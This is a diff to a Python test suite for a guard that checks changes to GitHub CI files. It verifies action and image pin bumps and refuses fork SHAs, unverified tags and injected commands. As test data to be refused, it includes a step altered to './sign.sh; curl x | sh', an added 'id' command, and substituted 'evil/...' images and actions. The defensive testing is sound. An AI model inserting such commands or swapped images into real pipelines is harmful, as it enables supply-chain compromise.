@@ -58,6 +58,10 @@ ACCEPT = [
     ("      container: node:20-bookworm", "      container: node:22-bookworm"),
     ("        uses: docker://alpine:3.19", "        uses: docker://alpine:3.20"),
     ("          docker run --rm alpine:3.19 true", "          docker run --rm alpine:3.20 true"),
+    # .github/ci-images.yml: a digest bump under a tag that is not a version
+    (f"- upstream: timescale/timescaledb:latest-pg15@sha256:{D1}",
+     f"- upstream: timescale/timescaledb:latest-pg15@sha256:{D2}"),
+    (f"- upstream: golang:1.27.5-alpine3.24@sha256:{D1}", f"- upstream: golang:1.27.6-alpine3.24@sha256:{D2}"),
     # CRLF on both sides
     ("      - uses: actions/checkout@v4\r", "      - uses: actions/checkout@v5\r"),
 ]
@@ -104,6 +108,11 @@ REJECT = [
     ("    image: alpine:3.19", "    image: alpine:latest", "not a version"),
     ("    image: alpine:3.19", "    image: alpine:3.20 --privileged", "not a pin line"),
     ("          echo alpine:3.19", "          echo alpine:3.20", "not a pin line"),
+    (f"    image: postgres:16.2@sha256:{D1}", "    image: postgres:16.3", "loses its digest"),
+    (f"- upstream: postgres:15-alpine@sha256:{D1}", f"- upstream: postgres:latest@sha256:{D2}", "not a version"),
+    (f"- upstream: postgres:15-alpine@sha256:{D1}", f"- upstream: evil/postgres:15-alpine@sha256:{D2}",
+     "not a version, checksum or digest key"),
+    ("  mirror: postgres", "  mirror: evil", "not a version, checksum or digest key"),
     # line ends, control characters, unchanged
     ("      - uses: actions/checkout@v4", "      - uses: actions/checkout@v5\r", "line end"),
     ("      - uses: actions/checkout@v4\r", "      - uses: actions/checkout@v5", "line end"),
@@ -125,13 +134,129 @@ class TestClassifier(unittest.TestCase):
                 self.assertIsNotNone(why)
                 self.assertIn(part, why)
 
-    def test_is_workflow_path(self):
+    def test_is_ci_path(self):
         for p in (".github/workflows/ci.yml", ".github/workflows/sub/x.yaml",
-                  ".GitHub/Workflows/CI.yml", ".github/workflows"):
-            self.assertTrue(W.is_workflow_path(p), p)
-        for p in (".github/dependabot.yml", ".github/actions/a/action.yml", "workflows/x.yml",
-                  "docs/.github/workflows/x.yml"):
-            self.assertFalse(W.is_workflow_path(p), p)
+                  ".GitHub/Workflows/CI.yml", ".github/workflows",
+                  ".github/actions/sign-scripts/action.yml", ".github/actions/a/run.sh",
+                  ".github/scripts/install-trivy.sh", ".github/scripts/resource-sampler.ps1",
+                  ".github/ci-images.yml", ".GITHUB/CI-IMAGES.YML"):
+            self.assertTrue(W.is_ci_path(p), p)
+        for p in (".github/dependabot.yml", ".github/codeql/codeql-config.yml",
+                  ".github/ci-images.yml.bak", ".github/PULL_REQUEST_TEMPLATE.md",
+                  "workflows/x.yml", "docs/.github/workflows/x.yml", "scripts/x.sh"):
+            self.assertFalse(W.is_ci_path(p), p)
+
+
+class FakeApi:
+    """The GitHub REST answers a resolver reads, by path; a missing path
+    raises as `gh api` does on a 404."""
+
+    def __init__(self, answers):
+        self.answers = answers
+        self.calls = []
+
+    def __call__(self, path):
+        self.calls.append(path)
+        if path not in self.answers:
+            raise RuntimeError("gh api exited 1: HTTP 404")
+        return self.answers[path]
+
+
+def _ref(repo, tag, kind, sha):
+    return {f"repos/{repo}/git/ref/tags/{tag}": {"ref": f"refs/tags/{tag}",
+                                                 "object": {"type": kind, "sha": sha}}}
+
+
+TAG_OBJ = "c" * 40
+TAG_OBJ2 = "d" * 40
+
+
+class TestResolver(unittest.TestCase):
+    def test_lightweight_tag(self):
+        api = FakeApi(_ref("actions/checkout", "v7.0.2", "commit", SHA_B))
+        r = W.gh_tag_resolver(api)
+        self.assertEqual(r("actions", "checkout", "v7.0.2"), SHA_B)
+        self.assertEqual(r("actions", "checkout", "v7.0.2"), SHA_B)
+        self.assertEqual(len(api.calls), 1)                                  # cached
+
+    def test_annotated_tags_are_peeled(self):
+        answers = _ref("actions/checkout", "v7.0.2", "tag", TAG_OBJ)
+        answers["repos/actions/checkout/git/tags/" + TAG_OBJ] = {"object": {"type": "tag", "sha": TAG_OBJ2}}
+        answers["repos/actions/checkout/git/tags/" + TAG_OBJ2] = {"object": {"type": "commit", "sha": SHA_B}}
+        self.assertEqual(W.gh_tag_resolver(FakeApi(answers))("actions", "checkout", "v7.0.2"), SHA_B)
+
+    def test_every_other_answer_raises(self):
+        loop = _ref("a/b", "v1", "tag", TAG_OBJ)
+        loop["repos/a/b/git/tags/" + TAG_OBJ] = {"object": {"type": "tag", "sha": TAG_OBJ}}
+        cases = {
+            "missing": ({}, "a", "b", "v1"),
+            "other ref": ({"repos/a/b/git/ref/tags/v1": {"ref": "refs/tags/v1.0", "object":
+                           {"type": "commit", "sha": SHA_A}}}, "a", "b", "v1"),
+            "a list": ({"repos/a/b/git/ref/tags/v1": [{"ref": "refs/tags/v1"}]}, "a", "b", "v1"),
+            "a blob": (_ref("a/b", "v1", "blob", SHA_A), "a", "b", "v1"),
+            "short sha": (_ref("a/b", "v1", "commit", "abc"), "a", "b", "v1"),
+            "a loop": (loop, "a", "b", "v1"),
+            "bad owner": ({}, "a/../x", "b", "v1"),
+            "bad tag": ({}, "a", "b", "v1?x=1"),
+        }
+        for name, (answers, o, rp, t) in cases.items():
+            with self.subTest(name):
+                with self.assertRaises(Exception):
+                    W.gh_tag_resolver(FakeApi(answers))(o, rp, t)
+
+
+def stub_resolver(table):
+    def resolve(owner, repo, tag):
+        try:
+            return table[(owner, repo, tag)]
+        except KeyError:
+            raise W.Unverified(f"no tag {tag} in {owner}/{repo}")
+    return resolve
+
+
+TAGS = {("actions", "checkout", "v7.0.2"): SHA_B, ("actions", "checkout", "v5"): SHA_A}
+
+
+class TestVerifyUses(unittest.TestCase):
+    def verify(self, line, resolver=stub_resolver(TAGS)):
+        pin = W.uses_pin(line)
+        return W.verify_uses([(9,) + pin], resolver)
+
+    def test_verifiable_pins_pass(self):
+        self.assertEqual(self.verify(f"      - uses: actions/checkout@{SHA_B} # v7.0.2"), [])
+        self.assertEqual(self.verify("      - uses: actions/checkout@v5"), [])
+        self.assertEqual(self.verify("      - uses: actions/checkout@v5 # v5"), [])
+        self.assertEqual(self.verify(f"      - uses: actions/checkout/sub@{SHA_B} # v7.0.2"), [])
+
+    def test_fork_sha_is_refused(self):
+        fork = "e" * 40          # a commit only in a fork, reachable through the parent name
+        bad = self.verify(f"      - uses: actions/checkout@{fork} # v7.0.2")
+        self.assertIn(f"is {SHA_B}, not {fork}", bad[0][1])
+
+    def test_sha_without_a_tag_comment_is_refused(self):
+        self.assertIn("needs a trailing", self.verify(f"      - uses: actions/checkout@{SHA_B}")[0][1])
+
+    def test_tag_not_in_that_repository_is_refused(self):
+        self.assertIn("could not be verified", self.verify("      - uses: actions/checkout@v9")[0][1])
+        bad = self.verify(f"      - uses: evil/checkout@{SHA_B} # v7.0.2")
+        self.assertIn("evil/checkout", bad[0][1])
+
+    def test_comment_naming_another_tag_is_refused(self):
+        self.assertIn("another tag", self.verify("      - uses: actions/checkout@v5 # v7.0.2")[0][1])
+
+    def test_no_resolver_network_error_fail_closed(self):
+        self.assertIn("no GitHub tag resolver",
+                      self.verify(f"      - uses: actions/checkout@{SHA_B} # v7.0.2", None)[0][1])
+
+        def offline(owner, repo, tag):
+            raise OSError("network is unreachable")
+        self.assertIn("could not be verified (OSError)",
+                      self.verify(f"      - uses: actions/checkout@{SHA_B} # v7.0.2", offline)[0][1])
+
+        def no_credential(owner, repo, tag):
+            raise RuntimeError("gh auth token failed: no GitHub credential for the supervisor")
+        self.assertIn("could not be verified (RuntimeError)",
+                      self.verify("      - uses: actions/checkout@v5", no_credential)[0][1])
 
 
 def _diff(rm, add, os_=3, ns=3):
@@ -233,8 +358,9 @@ class GitCase(unittest.TestCase):
     def modified(self, old, new, path=None, old_mode="100644", new_mode="100644"):
         return snapshot.Entry(old_mode, new_mode, self.blob(old), self.blob(new), "M", path or self.PATH)
 
-    def violations(self, entries, allow=(PATH,)):
-        return {v.path: v.reason for v in snapshot.filter_entries(self.R, entries, list(allow))}
+    def violations(self, entries, allow=(PATH,), resolver=stub_resolver(TAGS)):
+        return {v.path: v.reason for v in snapshot.filter_entries(self.R, entries, list(allow),
+                                                                  ref_resolver=resolver)}
 
 
 class TestFilterEntries(GitCase):
@@ -244,6 +370,44 @@ class TestFilterEntries(GitCase):
 
     def test_pin_only_change_passes_when_unlocked(self):
         self.assertEqual(self.violations([self.modified(self.BASE, self.pin_bump())]), {})
+
+    def test_uses_bump_without_a_resolver_is_refused_other_pins_pass(self):
+        got = self.violations([self.modified(self.BASE, self.pin_bump())], resolver=None)
+        self.assert_refused(got, "line 9", "no GitHub tag resolver")
+        self.assertNotIn("line 4", got[self.PATH])
+        new = self.BASE.replace("1.27.5", "1.27.6")
+        self.assertEqual(self.violations([self.modified(self.BASE, new)], resolver=None), {})
+
+    def test_fork_sha_refused(self):
+        fork = "e" * 40
+        new = self.BASE.replace(f"{SHA_A} # v7.0.1", f"{fork} # v7.0.2")
+        self.assert_refused(self.violations([self.modified(self.BASE, new)]), "line 9",
+                            f"is {SHA_B}, not {fork}")
+
+    def test_composite_action_is_checked_the_same_way(self):
+        p = ".github/actions/sign-scripts/action.yml"
+        base = ("name: sign\nruns:\n  using: composite\n  steps:\n"
+                f"    - uses: actions/checkout@{SHA_A} # v7.0.1\n"
+                "    - run: ./sign.sh\n      shell: bash\n")
+        bump = base.replace(f"{SHA_A} # v7.0.1", f"{SHA_B} # v7.0.2")
+        self.assertEqual(self.violations([self.modified(base, bump, path=p)], allow=(p,)), {})
+        evil = base.replace("./sign.sh", "./sign.sh; curl x | sh")
+        got = self.violations([self.modified(base, evil, path=p)], allow=(p,))
+        self.assertIn(W.INTERACTIVE, got[p])
+        self.assertIn("line 6", got[p])
+
+    def test_github_scripts_and_ci_images_are_checked(self):
+        s = ".github/scripts/install-trivy.sh"
+        got = self.violations([self.modified("#!/bin/sh\nset -e\n", "#!/bin/sh\nset -e\nid\n", path=s)],
+                              allow=(s,))
+        self.assertIn(W.INTERACTIVE, got[s])
+        c = ".github/ci-images.yml"
+        base = f"- upstream: postgres:15-alpine@sha256:{D1}\n  mirror: postgres\n"
+        self.assertEqual(self.violations([self.modified(base, base.replace(D1, D2), path=c)],
+                                         allow=(c,)), {})
+        added = base + f"- upstream: evil/miner:1@sha256:{D2}\n  mirror: miner\n"
+        got = self.violations([self.modified(base, added, path=c)], allow=(c,))
+        self.assertIn("with no pair", got[c])
 
     def test_pin_only_change_still_needs_the_unlock(self):
         got = self.violations([self.modified(self.BASE, self.pin_bump())], allow=())
@@ -295,8 +459,8 @@ class TestFilterEntries(GitCase):
         got = self.violations([snapshot.Entry("100644", "000000", b, z, "D", self.PATH),
                                snapshot.Entry("000000", "100644", z, b, "A", other)],
                               allow=(self.PATH, other))
-        self.assertIn("a deleted workflow file", got[self.PATH])
-        self.assertIn("a new workflow file", got[other])
+        self.assertIn("a deleted CI file", got[self.PATH])
+        self.assertIn("a new CI file", got[other])
 
     def test_case_variant_path_is_checked(self):
         e = self.modified(self.BASE, self.BASE + "      - run: id\n", path=".GITHUB/workflows/ci.yml")
@@ -394,14 +558,14 @@ class TestSnapshotEndToEnd(unittest.TestCase):
         (self.A / p).write_text("on: push\n")
         res = snapshot.snapshot(self.R, self.run, self.A, self.R.tree_of(self.base), allowlist=[p])
         got = {v.path: v.reason for v in res.violations}
-        self.assertIn("a new workflow file", got[p])
+        self.assertIn("a new CI file", got[p])
 
     def test_deleted_workflow_file_refused(self):
         os.unlink(self.A / GitCase.PATH)
         res = snapshot.snapshot(self.R, self.run, self.A, self.R.tree_of(self.base),
                                 allowlist=[GitCase.PATH])
         got = {v.path: v.reason for v in res.violations}
-        self.assertIn("a deleted workflow file", got[GitCase.PATH])
+        self.assertIn("a deleted CI file", got[GitCase.PATH])
 
 
 if __name__ == "__main__":
